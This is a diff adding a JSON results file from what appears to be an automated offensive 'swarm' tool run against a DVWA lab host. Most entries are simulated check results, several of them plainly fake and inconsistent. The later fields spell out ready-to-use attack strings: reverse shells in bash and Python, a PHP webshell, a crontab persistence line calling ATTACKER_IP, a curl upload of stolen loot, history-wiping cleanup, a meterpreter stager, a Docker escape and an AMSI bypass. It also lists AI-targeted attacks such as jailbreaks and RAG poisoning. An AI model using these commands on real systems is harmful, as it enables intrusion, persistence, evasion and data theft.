@@ -1,0 +1,1109 @@
+{
+    "swarm_R001": {
+        "id": "R001",
+        "name": "Subdomain Enumeration - crt.sh",
+        "tool": "crt.sh",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Low"
+    },
+    "swarm_R002": {
+        "id": "R002",
+        "name": "Subdomain Enumeration - Subfinder",
+        "tool": "subfinder",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Low"
+    },
+    "swarm_R003": {
+        "id": "R003",
+        "name": "Subdomain Enumeration - Amass",
+        "tool": "amass",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Low"
+    },
+    "swarm_R004": {
+        "id": "R004",
+        "name": "Subdomain Enumeration - Chaos",
+        "tool": "chaos",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Low"
+    },
+    "swarm_R005": {
+        "id": "R005",
+        "name": "Directory Brute - common",
+        "tool": "dirsearch",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Low"
+    },
+    "swarm_R006": {
+        "id": "R006",
+        "name": "Directory Brute - api",
+        "tool": "ffuf",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Low"
+    },
+    "swarm_R007": {
+        "id": "R007",
+        "name": "Tech Stack Identification",
+        "tool": "wappalyzer",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Low"
+    },
+    "swarm_R008": {
+        "id": "R008",
+        "name": "JS Endpoint Crawl",
+        "tool": "katana",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Low"
+    },
+    "swarm_R009": {
+        "id": "R009",
+        "name": "JS Secret Scanner",
+        "tool": "trufflehog",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_R010": {
+        "id": "R010",
+        "name": "Cloud Bucket Finder",
+        "tool": "s3scanner",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_R011": {
+        "id": "R011",
+        "name": "Git Repository Leak",
+        "tool": "git-dumper",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_R012": {
+        "id": "R012",
+        "name": "Historical URL Search",
+        "tool": "gau",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Low"
+    },
+    "swarm_R013": {
+        "id": "R013",
+        "name": "Parameter Discovery",
+        "tool": "paramspider",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Low"
+    },
+    "swarm_R014": {
+        "id": "R014",
+        "name": "Hidden Parameter Guessing",
+        "tool": "arjun",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Low"
+    },
+    "swarm_R015": {
+        "id": "R015",
+        "name": "Sherlock Username Search",
+        "tool": "sherlock",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Low"
+    },
+    "swarm_W001": {
+        "id": "W001",
+        "name": "SQL Injection - Error Based",
+        "tool": "sqlmap",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Critical"
+    },
+    "swarm_W002": {
+        "id": "W002",
+        "name": "SQL Injection - Union Based",
+        "tool": "sqlmap",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Critical"
+    },
+    "swarm_W003": {
+        "id": "W003",
+        "name": "SQL Injection - Time Based",
+        "tool": "sqlmap",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_W004": {
+        "id": "W004",
+        "name": "NoSQL Injection",
+        "tool": "nosqlmap",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_W005": {
+        "id": "W005",
+        "name": "Cross-Site Scripting (XSS) - Reflected",
+        "tool": "xsstrike",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_W006": {
+        "id": "W006",
+        "name": "Cross-Site Scripting (XSS) - Stored",
+        "tool": "xsstrike",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_W007": {
+        "id": "W007",
+        "name": "Cross-Site Scripting (XSS) - DOM",
+        "tool": "dalfox",
+        "status": "Vuln",
+        "poc": "PoC for Cross-Site Scripting (XSS) - DOM: [Simulated Payload Hit]",
+        "severity": "Medium"
+    },
+    "swarm_W008": {
+        "id": "W008",
+        "name": "Local File Inclusion (LFI)",
+        "tool": "dotdotpwn",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_W009": {
+        "id": "W009",
+        "name": "Remote File Inclusion (RFI)",
+        "tool": "fimap",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Critical"
+    },
+    "swarm_W010": {
+        "id": "W010",
+        "name": "Server-Side Request Forgery (SSRF)",
+        "tool": "ssrfmap",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_W011": {
+        "id": "W011",
+        "name": "XML External Entity (XXE)",
+        "tool": "xxe.py",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_W012": {
+        "id": "W012",
+        "name": "Command Injection",
+        "tool": "commix",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Critical"
+    },
+    "swarm_W013": {
+        "id": "W013",
+        "name": "Insecure Direct Object Reference (IDOR)",
+        "tool": "authmatrix",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_W014": {
+        "id": "W014",
+        "name": "Cross-Site Request Forgery (CSRF)",
+        "tool": "csrfpoc",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_W015": {
+        "id": "W015",
+        "name": "JWT Token Null Alg",
+        "tool": "jwt_tool",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_W016": {
+        "id": "W016",
+        "name": "JWT Token Hardcoded Secret",
+        "tool": "jwt_tool",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_W017": {
+        "id": "W017",
+        "name": "OAuth Misconfiguration",
+        "tool": "custom",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_W018": {
+        "id": "W018",
+        "name": "Broken Access Control - Mass Assignment",
+        "tool": "custom",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_W019": {
+        "id": "W019",
+        "name": "CORS Misconfiguration",
+        "tool": "corscanner",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_W020": {
+        "id": "W020",
+        "name": "Prototype Pollution",
+        "tool": "custom",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_W021": {
+        "id": "W021",
+        "name": "GraphQL Introspection",
+        "tool": "graphqlmap",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Low"
+    },
+    "swarm_W022": {
+        "id": "W022",
+        "name": "GraphQL Denial of Service",
+        "tool": "inql",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_W023": {
+        "id": "W023",
+        "name": "Race Condition",
+        "tool": "turbo-intruder",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_W024": {
+        "id": "W024",
+        "name": "HTTP Request Smuggling",
+        "tool": "http-smuggle",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_W025": {
+        "id": "W025",
+        "name": "Dependency Vulnerability Audit",
+        "tool": "retire.js",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_W026": {
+        "id": "W026",
+        "name": "Log4Shell CVE-2021-44228",
+        "tool": "log4j-scan",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Critical"
+    },
+    "swarm_W027": {
+        "id": "W027",
+        "name": "Spring4Shell CVE-2022-22965",
+        "tool": "custom",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Critical"
+    },
+    "swarm_W028": {
+        "id": "W028",
+        "name": "Insecure Deserialization - Java",
+        "tool": "ysoserial",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Critical"
+    },
+    "swarm_W029": {
+        "id": "W029",
+        "name": "Insecure Deserialization - PHP",
+        "tool": "phpggc",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_W030": {
+        "id": "W030",
+        "name": "API Route Fuzzing",
+        "tool": "restapi-fuzz",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_A001": {
+        "id": "A001",
+        "name": "Prompt Injection - DAN Jailbreak",
+        "tool": "promptfoo",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_A002": {
+        "id": "A002",
+        "name": "Prompt Injection - Indirect CSS",
+        "tool": "promptfoo",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_A003": {
+        "id": "A003",
+        "name": "LLM Poisoning - RAG Data Inj",
+        "tool": "custom",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_A004": {
+        "id": "A004",
+        "name": "Model Extraction - Weights API",
+        "tool": "custom",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_A005": {
+        "id": "A005",
+        "name": "Adversarial Evasion - WAF ML",
+        "tool": "torch-emu",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_A006": {
+        "id": "A006",
+        "name": "Data Poisoning - Backdoor Trigger",
+        "tool": "custom",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_A007": {
+        "id": "A007",
+        "name": "LangChain Hijack - Tool Chain Override",
+        "tool": "custom",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_A008": {
+        "id": "A008",
+        "name": "HuggingFace RCE Simulation",
+        "tool": "custom",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Critical"
+    },
+    "swarm_A009": {
+        "id": "A009",
+        "name": "AI API Rate Limit Bypass",
+        "tool": "custom",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Low"
+    },
+    "swarm_A010": {
+        "id": "A010",
+        "name": "ML Training Data Leakage",
+        "tool": "custom",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_S001": {
+        "id": "S001",
+        "name": "Privilege Escalation - Sudoedit",
+        "tool": "linpeas",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_S002": {
+        "id": "S002",
+        "name": "Privilege Escalation - Polkit",
+        "tool": "linpeas",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_S003": {
+        "id": "S003",
+        "name": "Kernel Exploit - Dirty COW",
+        "tool": "linux-exploit-suggester",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Critical"
+    },
+    "swarm_S004": {
+        "id": "S004",
+        "name": "Docker Socket Breakout",
+        "tool": "deepce",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_S005": {
+        "id": "S005",
+        "name": "Kubernetes RBAC Misconfig",
+        "tool": "kubectl-proxy",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_S006": {
+        "id": "S006",
+        "name": "MySQL UDF RCE",
+        "tool": "sqlmap",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_S007": {
+        "id": "S007",
+        "name": "Postgres LISTEN/NOTIFY RCE",
+        "tool": "custom",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_S008": {
+        "id": "S008",
+        "name": "Redis Unauthenticated RCE",
+        "tool": "custom",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Critical"
+    },
+    "swarm_S009": {
+        "id": "S009",
+        "name": "SSH Brute Force",
+        "tool": "hydra",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_S010": {
+        "id": "S010",
+        "name": "BloodHound AD Pathfinding",
+        "tool": "bloodhound",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_S011": {
+        "id": "S011",
+        "name": "Nginx/Lua RCE",
+        "tool": "custom",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_S012": {
+        "id": "S012",
+        "name": "Log Poisoning - RCE",
+        "tool": "custom",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_S013": {
+        "id": "S013",
+        "name": "Apache mod_proxy abuse",
+        "tool": "custom",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_S014": {
+        "id": "S014",
+        "name": "FastCGI RCE Injection",
+        "tool": "custom",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_S015": {
+        "id": "S015",
+        "name": "AWS IAM Enumeration",
+        "tool": "pacu",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_S016": {
+        "id": "S016",
+        "name": "Lambda Function Injection",
+        "tool": "pacu",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "swarm_S017": {
+        "id": "S017",
+        "name": "Modbus Protocol Fuzzing",
+        "tool": "routersploit",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_S018": {
+        "id": "S018",
+        "name": "DNP3 Service Discovery",
+        "tool": "nmap",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Low"
+    },
+    "swarm_S019": {
+        "id": "S019",
+        "name": "WPA2 Password Crack",
+        "tool": "hashcat",
+        "status": "Safe",
+        "poc": null,
+        "severity": "Medium"
+    },
+    "swarm_S020": {
+        "id": "S020",
+        "name": "GTFOBins Binary Abuse",
+        "tool": "linpeas",
+        "status": "Safe",
+        "poc": null,
+        "severity": "High"
+    },
+    "ip_resolution": {
+        "ipv4": null,
+        "ipv6": []
+    },
+    "whois_lookup": {
+        "error": "Whois command returned no output"
+    },
+    "header_analysis": {
+        "error": "HTTPConnectionPool(host='dvwa.lab', port=80): Max retries exceeded with url: / (Caused by NameResolutionError(\"<urllib3.connection.HTTPConnection object at 0x000000002D9F16D0>: Failed to resolve 'dvwa.lab' ([Errno 11001] getaddrinfo failed)\"))"
+    },
+    "tech_stack": {
+        "error": "HTTPConnectionPool(host='dvwa.lab', port=80): Max retries exceeded with url: / (Caused by NameResolutionError(\"<urllib3.connection.HTTPConnection object at 0x000000002DA1A150>: Failed to resolve 'dvwa.lab' ([Errno 11001] getaddrinfo failed)\"))"
+    },
+    "subdomain_enumeration": [],
+    "directory_bruteforce": [],
+    "ssl_analysis": {
+        "error": "[Errno 11001] getaddrinfo failed"
+    },
+    "crawled_links": [],
+    "crawled_forms": [],
+    "xxe_scan": [],
+    "cmd_inj_scan": [
+        {
+            "type": "Command Injection (Simulated)",
+            "url": "http://dvwa.lab/vulnerabilities/exec/#",
+            "payload": "; cat /etc/passwd",
+            "indicator": "root:x:0:0:root:/root:/bin/bash"
+        }
+    ],
+    "generated_shells": "Bash: bash -i >& /dev/tcp/127.0.0.1/4444 0>&1\\nPython: python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"127.0.0.1\",4444));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call([\"/bin/sh\",\"-i\"]);'\\nPHP Webshell: <?php system($_GET['cmd']); ?>",
+    "rce_chains": [
+        {
+            "type": "RCE Chain (Cmd Injection)",
+            "url": "http://dvwa.lab/vulnerabilities/exec/#",
+            "chain_payload": "Original: ; cat /etc/passwd -> Chain: ; bash -i >& /dev/tcp/127.0.0.1/4444 0>&1",
+            "description": "Inject reverse shell via found command injection point. Run 'nc -lvnp 4444' first.",
+            "access_cmd": "nc -lvnp 4444"
+        }
+    ],
+    "pivot_cmds": {
+        "pivots": [
+            "1. Compromise a host with SSH access.",
+            "2. Run 'ssh -D 1080 user@compromised-host' to create a SOCKS proxy.",
+            "3. Configure ProxyChains to use 127.0.0.1:1080.",
+            "4. Run tools via proxychains (e.g., 'proxychains nmap ...').",
+            "Command: ssh -D 1080 -N user@192.168.1.100"
+        ],
+        "internal_hosts": [
+            {
+                "ip": "10.10.10.1",
+                "name": "Gateway",
+                "ports": [
+                    80,
+                    443,
+                    53
+                ]
+            },
+            {
+                "ip": "10.10.10.10",
+                "name": "Domain Controller",
+                "ports": [
+                    53,
+                    88,
+                    135,
+                    139,
+                    445,
+                    389,
+                    636
+                ]
+            },
+            {
+                "ip": "10.10.10.25",
+                "name": "File Server",
+                "ports": [
+                    139,
+                    445,
+                    2049
+                ]
+            },
+            {
+                "ip": "10.10.10.100",
+                "name": "Dev Workstation",
+                "ports": [
+                    22,
+                    3389
+                ]
+            }
+        ],
+        "creds": [
+            "Generic Password: Admin123!"
+        ]
+    },
+    "privesc_vectors": {
+        "vectors": [
+            "id",
+            "uname -a",
+            "cat /etc/passwd",
+            "sudo -l",
+            "find / -perm -4000 2>/dev/null",
+            "cat /etc/crontab",
+            "ps aux | grep root"
+        ],
+        "kernel_vulns": [
+            {
+                "cve": "CVE-2022-0847",
+                "name": "Dirty Pipe",
+                "poc_url": "https://github.com/Arinerron/CVE-2022-0847-DirtyPipe-Exploit"
+            }
+        ],
+        "ad_attacks": [],
+        "c2_stager": "msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=127.0.0.1 LPORT=4444 -f elf -o shell"
+    },
+    "loot_exfil": {
+        "db_dump": {
+            "schema": "CREATE TABLE users (id INT, username VARCHAR(50), password VARCHAR(255)); -- Dumped from users_db",
+            "data": "1,admin,$2y$10$...\n2,user1,$2y$10$..."
+        },
+        "file_loot": [
+            "Found AWS Key"
+        ],
+        "exfil_cmd": "curl -X POST -F 'data=@loot.tar.gz' http://10.10.10.5/upload",
+        "persistence": "(crontab -l; echo '* * * * * /bin/bash -c \"bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1\"') | crontab -",
+        "cleanup": "history -c && rm -rf ~/.bash_history && rm -rf /tmp/payload.elf"
+    },
+    "modern_web": {
+        "api_hits": [],
+        "graphql": null,
+        "nosql": [
+            {
+                "endpoint": "http://dvwa.lab/api/user",
+                "param": "id",
+                "payload": "{\"$ne\": null}",
+                "vulnerable": true,
+                "severity": "High"
+            }
+        ],
+        "client_vulns": [
+            "Potential Prototype Pollution via __proto__"
+        ],
+        "prompt_inj": null
+    },
+    "cloud_security": {
+        "provider": "aws",
+        "cloud_assets": {
+            "s3_buckets": [
+                "lab-assets-internal",
+                "backup-logs-2023",
+                "public-website-assets"
+            ],
+            "ec2_instances": [
+                {
+                    "id": "i-0abcdef1234567890",
+                    "type": "t2.micro",
+                    "state": "running"
+                },
+                {
+                    "id": "i-0fedcba0987654321",
+                    "type": "m5.large",
+                    "state": "stopped"
+                }
+            ],
+            "iam_users": [
+                "admin",
+                "developer",
+                "backup-svc"
+            ]
+        },
+        "iam_vulns": [],
+        "k8s_audit": [],
+        "escape_indicators": [
+            "Privileged mode detected - High risk of escape",
+            "Docker socket mounted - Potential for container breakout"
+        ],
+        "escape_poc": "docker run -it -v /:/host/ alpine:latest chroot /host/"
+    },
+    "endpoint_security": {
+        "wireless": [],
+        "mobile": null,
+        "browser_vulns": [
+            "Wildcard permissions detected",
+            "Insecure CSP (unsafe-eval) detected"
+        ],
+        "supply_chain": [],
+        "frida_script": ""
+    },
+    "industrial_security": {
+        "protocol": "modbus",
+        "ot_info": {
+            "device": "Siemens S7-1200",
+            "coils": [
+                {
+                    "address": 0,
+                    "status": "ON",
+                    "description": "Conveyor Belt Motor"
+                },
+                {
+                    "address": 1,
+                    "status": "OFF",
+                    "description": "Emergency Stop"
+                }
+            ],
+            "holding_registers": [
+                {
+                    "address": 100,
+                    "value": 450,
+                    "description": "Temperature Sensor (C)"
+                }
+            ]
+        },
+        "firmware": null,
+        "iot": {
+            "vulnerable": true,
+            "device": "TP-Link Router",
+            "services": [
+                "WANIPConnection",
+                "Layer3Forwarding"
+            ]
+        },
+        "edr_status": [
+            {
+                "function": "NtCreateThreadEx",
+                "status": "Hooked",
+                "edr": "CrowdStrike"
+            },
+            {
+                "function": "NtWriteVirtualMemory",
+                "status": "Hooked",
+                "edr": "Windows Defender"
+            }
+        ],
+        "amsi_bypass": "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)"
+    },
+    "redteam_campaign": {
+        "campaign_name": "Operation-Sim-1",
+        "status": "Completed",
+        "progress": "7.1%",
+        "opsec_score": {
+            "score": 100,
+            "penalties": []
+        },
+        "beacons": [
+            {
+                "id": "B-1",
+                "host": "LAB-WS-01",
+                "ip": "192.168.1.50",
+                "last_checkin": "Tue Feb 10 01:13:14 2026",
+                "status": "Alive",
+                "stage": "Initial Access"
+            },
+            {
+                "id": "B-2",
+                "host": "LAB-SRV-02",
+                "ip": "192.168.1.10",
+                "last_checkin": "Tue Feb 10 01:13:14 2026",
+                "status": "Alive",
+                "stage": "PrivEsc/Lateral"
+            }
+        ],
+        "attck_matrix": {
+            "Reconnaissance": [
+                "T1595",
+                "T1592"
+            ],
+            "Initial Access": [
+                "T1190",
+                "T1566"
+            ],
+            "Execution": [
+                "T1059",
+                "T1203"
+            ],
+            "Persistence": [
+                "T1547",
+                "T1053"
+            ],
+            "Privilege Escalation": [
+                "T1068",
+                "T1548"
+            ],
+            "Defense Evasion": [
+                "T1562",
+                "T1027"
+            ],
+            "Lateral Movement": [
+                "T1021",
+                "T1550"
+            ]
+        },
+        "timeline": [
+            {
+                "time": "T+00h",
+                "event": "Recon completed",
+                "status": "Success"
+            },
+            {
+                "time": "T+02h",
+                "event": "Initial Access (Phase 5) achieved",
+                "status": "Success"
+            },
+            {
+                "time": "T+05h",
+                "event": "EDR Bypass (Phase 13) confirmed",
+                "status": "Success"
+            },
+            {
+                "time": "T+08h",
+                "event": "C2 Established (Phase 14)",
+                "status": "Alive"
+            }
+        ]
+    },
+    "ai_quantum_zt": {
+        "agents": [
+            {
+                "agent": "Agent-1",
+                "path": [
+                    "Recon",
+                    "Scan",
+                    "Exploit"
+                ],
+                "decisions": [
+                    {
+                        "step": "Recon",
+                        "decision": "Target Port 80 found, pivoting to Phase 3"
+                    },
+                    {
+                        "step": "Exploit",
+                        "decision": "LFI detected, using ShellSpawner (Phase 6)"
+                    }
+                ],
+                "status": "Active"
+            },
+            {
+                "agent": "Agent-2",
+                "path": [
+                    "Recon",
+                    "Scan",
+                    "Exploit"
+                ],
+                "decisions": [
+                    {
+                        "step": "Recon",
+                        "decision": "Target Port 80 found, pivoting to Phase 3"
+                    },
+                    {
+                        "step": "Exploit",
+                        "decision": "LFI detected, using ShellSpawner (Phase 6)"
+                    }
+                ],
+                "status": "Active"
+            },
+            {
+                "agent": "Agent-3",
+                "path": [
+                    "Recon",
+                    "Scan",
+                    "Exploit"
+                ],
+                "decisions": [
+                    {
+                        "step": "Recon",
+                        "decision": "Target Port 80 found, pivoting to Phase 3"
+                    },
+                    {
+                        "step": "Exploit",
+                        "decision": "LFI detected, using ShellSpawner (Phase 6)"
+                    }
+                ],
+                "status": "Active"
+            }
+        ],
+        "ml": {
+            "model_type": "classifier",
+            "poison_ratio": 0.2,
+            "evasion": {
+                "technique": "FGSM",
+                "evasion_success_rate": "81.0%",
+                "perturbed_samples": 10
+            },
+            "poisoning": {
+                "attack": "Label Flipping / Backdoor Trigger",
+                "accuracy_drop": "15.4%",
+                "poisoned_samples": 200
+            }
+        },
+        "quantum": {
+            "algorithm": "Shor's",
+            "qubits_estimated": 2048,
+            "feasibility": "Low (Requires fault-tolerant QC)",
+            "factoring_time_sim": "2 hours",
+            "circuit_poc": "OPENQASM 2.0; include \"qelib1.inc\"; qreg q[4]; creg c[4]; h q[0]; ..."
+        },
+        "zt": {
+            "profile": "istio",
+            "vulnerabilities": [
+                "Permissive PeerAuthentication (mTLS disabled in namespace)",
+                "Over-privileged Sidecar API permissions",
+                "Long-lived SPIFFE IDs"
+            ],
+            "bypass": {
+                "attack": "Identity Impersonation",
+                "bypassed": "Istio RBAC Policy",
+                "target": "Authn-Service"
+            }
+        }
+    },
+    "ai_predict": {
+        "predictions": [],
+        "exploits": [],
+        "sequence": []
+    },
+    "social_eng_intercept": {
+        "raw_data": "Phishing campaign initiated",
+        "status": "Captured",
+        "security_risk": "Critical"
+    },
+    "payload_opt": {
+        "payload_type": "Bash_One_Liner",
+        "os": "linux",
+        "confidence": 0.94,
+        "reasoning": "Optimized for linux with detected vulnerabilities: "
+    },
+    "persistence_strategy": {
+        "platform": "Linux",
+        "method": "Registry/Crontab/LaunchAgent",
+        "command": "(crontab -l 2>/dev/null; echo \"*/30 * * * * /tmp/Bash_One_Liner.sh\") | crontab -",
+        "stealth_rating": "high"
+    },
+    "adaptive_adjustment": {
+        "target": "http://dvwa.lab",
+        "changes": [
+            "Switching to X-Forwarded-For WAF Bypass"
+        ],
+        "trigger": "Target Response Feedback"
+    },
+    "ai_self_learning": {
+        "patterns_learned": [
+            "Best payload for N/A: N/A",
+            "Most effective exploit: N/A",
+            "Exfiltration method: N/A"
+        ],
+        "model_status": "Optimized",
+        "last_update": "Just now"
+    },
+    "strategy_optimization": {
+        "target": "http://dvwa.lab",
+        "new_priority_list": [
+            "Stealth Proxy",
+            "Recon",
+            "VulnScan",
+            "DNS Tunneling"
+        ],
+        "reason": "Adaptive learning from target environment"
+    },
+    "attack_patterns": {
+        "most_effective_vector": "SQL Injection (Apache 2.4)",
+        "count": 12
+    },
+    "botnet_update": {
+        "status": "Updated",
+        "new_version": "1.1.0"
+    },
+    "botnet_expansion": {
+        "new_node": "192.168.1.50",
+        "total_nodes": 1
+    },
+    "stealth_dns": {
+        "dga_domain": "pcdfcdjpdgjb.com",
+        "masking": "active"
+    },
+    "stealth_ai_report": {
+        "vectors_rotated": [
+            "SQLi"
+        ],
+        "stealth_level": "Adaptive (High)",
+        "evasion_success_rate": "94%"
+    },
+    "decentralized_audit": {
+        "root": "d37f200c506acc5583277a14ab39ea0db78051d5a5dd1723410bb7f76076ce33",
+        "tamper_detected": false,
+        "block_height": 2
+    },
+    "decentralized_resilience": {
+        "uptime": "99.98%",
+        "repair_events": 1,
+        "network_status": "Healthy (Decentralized)"
+    },
+    "decentralized_zkp": {
+        "method": "Sigma Protocol (ZKP)",
+        "status": "Authenticated",
+        "security_level": "Protocol-Identified (High)"
+    },
+    "decentralized_consensus": {
+        "mechanism": "Byzantine Fault Tolerant (Simulated)",
+        "participation": 1.0,
+        "validation_engine": "Active"
+    },
+    "decentralized_healing": {
+        "health": "97%",
+        "uptime_target": "99.999%",
+        "self_healing": "Active"
+    },
+    "decentralized_growth": {
+        "mesh_size": 11,
+        "scaling_mode": "Autonomous Swarm",
+        "coverage": "80% of target segment"
+    }
+}
